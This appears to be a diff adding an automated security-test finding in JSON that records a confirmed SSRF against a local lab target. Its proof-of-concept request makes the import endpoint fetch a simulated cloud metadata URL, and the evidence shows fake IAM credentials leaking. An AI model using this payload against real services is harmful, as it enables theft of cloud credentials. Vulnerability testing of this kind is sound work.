@@ -1,0 +1,17 @@
+{
+  "id": "owasp-008-finding",
+  "title": "Server-Side Request Forgery (SSRF)",
+  "vuln_class": "ssrf",
+  "target": "http://127.0.0.1:4008",
+  "component": "POST /api/documents/import",
+  "severity": "medium",
+  "verdict": "confirmed",
+  "poc": {
+    "reproduction_vector": "POST http://127.0.0.1:4008/api/documents/import with JSON body {\"url\": \"http://127.0.0.1:4208/latest/meta-data/iam/security-credentials/role\"}",
+    "observed_side_effect": "SSRF CONFIRMED: app fetched internal metadata; IAM creds exfiltrated.",
+    "tool": "single-target PoC via GuardedRunner",
+    "raw_evidence": "-- Starting the simulated INTERNAL metadata service (127.0.0.1:4208)\n\n-- Attacker asks the import feature to fetch the internal metadata URL:\n   url = http://127.0.0.1:4208/latest/meta-data/iam/security-credentials/role\n   {\"message\":\"document imported\",\"importedFrom\":\"http://127.0.0.1:4208/latest/meta-data/iam/security-credentials/role\",\"content\":\"{\\\"Code\\\":\\\"Success\\\",\\\"AccessKeyId\\\":\\\"AKIA_FAKE_INTERNAL_0xDEADBEEF\\\",\\\"SecretAccessKey\\\":\\\"FAKE/internal-secret-do-not-exfiltrate\\\",\\\"Token\\\":\\\"FAKE-session-token\\\"}\"}\n>>> SSRF CONFIRMED: app fetched internal metadata; IAM creds exfiltrated."
+  },
+  "judge_reasoning": null,
+  "created_at": "2026-11-24T00:00:00Z"
+}
